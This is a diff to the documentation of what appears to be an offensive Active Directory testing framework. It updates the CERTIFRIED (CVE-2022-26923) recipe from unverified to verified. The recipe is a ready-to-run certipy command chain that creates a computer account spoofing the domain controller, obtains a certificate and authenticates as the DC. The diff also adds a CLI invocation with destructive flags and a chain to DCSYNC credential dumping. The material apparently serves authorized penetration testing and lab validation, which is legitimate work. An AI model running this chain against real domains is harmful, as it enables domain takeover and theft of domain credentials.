@@ -575,20 +575,22 @@ when request encryption is not enforced. Identical chassis otherwise.
   ```
 - **Chain edge:** `pre={S0_user_creds}` → `eff={dc_tgt}`.
 
-### CERTIFRIED (CVE-2022-26923) (class `adcs`, terminal `cert_issued_and_used`, mutating, **unverified**)
+### CERTIFRIED (CVE-2022-26923) (class `adcs`, terminal `cert_issued_and_used`, mutating, **verified**)
 
 Creates a computer account, sets its `dNSHostName` to the DC's (the CVE spoof),
 enrolls a Machine cert as the DC, PKINITs as the DC, then deletes the computer with a
 positive LDAP read-back.
 
-- **Recipe:** `N1 CERTIFRIED (CVE-2022-26923) = certipy account create -dns <dc_fqdn> (MAQ>0) ; certipy req -template Machine -ca <ca> -target <ca_host> ; certipy auth -pfx (PKINIT as DC) ; ROLLBACK delete computer + positive LDAP read-back + destroy pfx (recipe-known, NOT lab-proven)`
-- **Prerequisites:** domain creds able to create a computer (MachineAccountQuota > 0); an AD CS CA. **Mutating** (computer created + cert issued) — rollback deletes the computer (verified bind-ok AND computer-absent) and destroys the PFX. `verified_recipe=False`.
-- **GOAD status:** a 29 Nov 2026 low-privilege run created the computer and obtained a Machine certificate, but PKINIT failed. The creating identity could not delete the computer; a lab Domain Admin removed it and a read-back confirmed absence. The executor now answers Certipy's deletion confirmation prompt, but rollback still requires directory delete rights. This recipe remains unverified and should be attempted only with a confirmed cleanup identity.
+- **Recipe:** `N1 CERTIFRIED (CVE-2022-26923) = certipy account create -dns <dc_fqdn> (MAQ>0) ; certipy req -template Machine -ca <ca> -target <ca_host> ; certipy auth -pfx (PKINIT as DC) ; ROLLBACK delete computer + positive LDAP read-back + destroy pfx`.
+- **Prerequisites:** domain creds able to create a computer (MachineAccountQuota > 0); a susceptible AD CS CA. **Mutating** (computer created + cert issued). Rollback deletes the computer (verified bind-ok AND computer-absent) and destroys the PFX/cache. `verified_recipe=True` after a low-privilege CLI proof and `CERTIFRIED → DCSYNC` chain, both independently scored `proved`.
+- **Cleanup identity:** `--cleanup-as-cred` selects a second credential from the private store for deletion and read-back only. The create, request, and PKINIT steps continue under the low-privilege identity. If that identity cannot delete the computer and no suitable cleanup selector is supplied, the rollback is unverified and chaining halts. This selector is also available to `chain` and gated `autopwn --execute`.
 - **Run:** `--target` → `ca_host`. Params: `ca_host`, `ca`, `new_computer` (default `<user>_cmp_certifried`), `dc_fqdn` (the DC FQDN to spoof — operator-supplied, no default).
   ```bash
-  python -m purplesploit.validation.cli run CERTIFRIED \
-    --domain <d> --dc-ip <ip> --user <u> --password <p> --target <ca_host> \
-    --param ca=<CA_NAME> --param dc_fqdn=<dc.fqdn>
+  purplesploit validate run CERTIFRIED \
+    --domain <d> --dc-ip <ip> --output ./engagement \
+    --as-cred <low-privilege-selector> --cleanup-as-cred <cleanup-selector> \
+    --target <ca_host> --param ca=<CA_NAME> --param dc_fqdn=<dc.fqdn> \
+    --yes --allow-destructive
   ```
 - **Chain edge:** `pre={S0_user_creds}` → `eff={dc_tgt}`.
 
@@ -947,7 +949,7 @@ receipt = edge.run(ctx, finding)
 | ADCS-ESC1 | adcs | cert_issued_and_used | yes | – | yes | `ca_host` | run/pipeline only |
 | ESC8 | adcs | cert_issued_and_used | yes | – | yes | `ca_host` | S0_user_creds → dc_tgt |
 | ESC11 | adcs | cert_issued_and_used | yes | – | yes | `ca_host` | S0_user_creds → dc_tgt |
-| CERTIFRIED | adcs | cert_issued_and_used | yes | – | **no** | `ca_host` | S0_user_creds → dc_tgt |
+| CERTIFRIED | adcs | cert_issued_and_used | yes | – | yes | `ca_host` | S0_user_creds → dc_tgt |
 | COERCION | coerce | authn_success | – | – | **no** | `victim_dc` | run/pipeline only |
 | NTLM-RELAY | relay | replication_dump / rbcd_access | mode | – | **no** | `relay_target` | run/pipeline only |
 | DCSYNC | dcsync | replication_dump | – | – | yes | `dc_host` | {dc_tgt, da_creds} → {krbtgt, S_DA} |
